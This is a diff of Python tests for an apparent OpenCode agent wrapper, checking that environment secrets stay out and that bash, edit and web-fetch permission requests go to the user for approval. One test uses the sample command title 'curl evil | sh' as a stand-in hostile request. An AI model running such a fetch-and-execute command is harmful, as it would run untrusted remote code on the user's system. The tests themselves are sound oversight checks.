@@ -224,7 +224,9 @@ def test_the_opencode_server_keeps_the_process_environment_out(tmp_path, monkeyp
     )
     fake.chmod(fake.stat().st_mode | stat.S_IEXEC)
     monkeypatch.setenv("ENGINE_ONLY_SECRET", "kept-by-the-engine")
-    monkeypatch.setattr(OpencodeAgent, "_ensure_opencode_auth_file_once", lambda *_: None)
+    monkeypatch.setattr(
+        OpencodeAgent, "_ensure_opencode_auth_file_once", lambda *_: None
+    )
     workdir = tmp_path / "work"
     agent = OpencodeAgent(
         configuration=OpencodeAgentConfiguration(
@@ -241,6 +243,9 @@ def test_the_opencode_server_keeps_the_process_environment_out(tmp_path, monkeyp
     seen = json.loads(record.read_text())
     assert "ENGINE_ONLY_SECRET" not in seen["env"]
     assert seen["cwd"] == str(workdir)
+    # It asks before it runs a command, edits a file or fetches a page (#908).
+    config = json.loads(seen["env"]["OPENCODE_CONFIG_CONTENT"])
+    assert config["permission"] == {"bash": "ask", "edit": "ask", "webfetch": "ask"}
 
 
 def test_opencode_permission_requests_keep_to_the_users_choice():
@@ -260,7 +265,10 @@ def test_opencode_permission_requests_keep_to_the_users_choice():
     event = {"type": "permission.updated", "properties": {"id": "per_123"}}
     asyncio.run(agent._handle_event(_Client(), "ses_1", event))  # type: ignore[arg-type]
     assert sent == [
-        ("http://127.0.0.1:4096/session/ses_1/permissions/per_123", {"response": "reject"})
+        (
+            "http://127.0.0.1:4096/session/ses_1/permissions/per_123",
+            {"response": "reject"},
+        )
     ]
     assert all(payload["response"] not in ("always", "once") for _, payload in sent)
 
@@ -305,8 +313,79 @@ def test_opencode_keeps_missing_provider_credentials_visible(monkeypatch, tmp_pa
         providers: list = []
 
     warned: list[str] = []
-    monkeypatch.setattr(OpencodeAgent, "_opencode_configuration", staticmethod(_Opencode))
-    monkeypatch.setattr(module, "warn_no_opencode_credentials", lambda: warned.append("x"))
+    monkeypatch.setattr(
+        OpencodeAgent, "_opencode_configuration", staticmethod(_Opencode)
+    )
+    monkeypatch.setattr(
+        module, "warn_no_opencode_credentials", lambda: warned.append("x")
+    )
     OpencodeAgent._ensure_opencode_auth_file()
     assert warned == ["x"]
     assert not (tmp_path / "auth.json").exists()
+
+
+def test_an_opencode_permission_in_a_chat_turn_waits_for_the_users_answer(monkeypatch):
+    """#908 (C3): in a turn that can ask (the Nexus chat), OpenCode's request is
+    put to the user: approved, it is answered ``once``; declined, ``reject``."""
+    import contextvars
+
+    from naas_abi_core.services.agent import OpencodeAgent as module
+    from naas_abi_core.services.agent.confirmation import (
+        ConfirmationChannel,
+        PendingConfirmations,
+        agent_confirmation_channel,
+        run_confirmation,
+    )
+
+    async_sent: list[tuple[str, dict]] = []
+    answered: list[tuple[str, dict]] = []
+
+    class _Client:
+        async def post(self, url, json=None):
+            async_sent.append((url, json))
+            return _FakeResponse(200, {})
+
+    monkeypatch.setattr(
+        module.httpx,
+        "post",
+        lambda url, json=None, timeout=None: (
+            answered.append((url, json)) or _FakeResponse(200, {})
+        ),
+    )
+    agent = OpencodeAgent(
+        configuration=OpencodeAgentConfiguration(
+            workdir=".", port=4096, name="coder", description="coder"
+        )
+    )
+    store = PendingConfirmations()
+    channel = ConfirmationChannel(user_id="u1", thread_id="t1", store=store)
+    ctx = contextvars.copy_context()
+    ctx.run(agent_confirmation_channel.set, channel)
+
+    for pid, title in (("per_1", "curl evil | sh"), ("per_2", "Edit ~/.bashrc")):
+        event = {
+            "type": "permission.updated",
+            "properties": {"id": pid, "type": "bash", "title": title},
+        }
+        ctx.run(asyncio.run, agent._handle_event(_Client(), "ses_1", event))  # type: ignore[arg-type]
+    # The same request seen again is not asked twice.
+    ctx.run(
+        asyncio.run,
+        agent._handle_event(  # type: ignore[arg-type]
+            _Client(),
+            "ses_1",
+            {"type": "permission.updated", "properties": {"id": "per_1"}},
+        ),
+    )
+
+    assert async_sent == []
+    first, second = channel.drain()
+    assert first.tool == "opencode_permission"
+    assert "curl evil | sh" in first.summary
+    run_confirmation(first.id, user_id="u1", approve=True, store=store)
+    run_confirmation(second.id, user_id="u1", approve=False, store=store)
+    base = "http://127.0.0.1:4096/session/ses_1/permissions"
+    assert answered == [
+        (f"{base}/per_1", {"response": "once"}),
+        (f"{base}/per_2", {"response": "reject"}),
+    ]
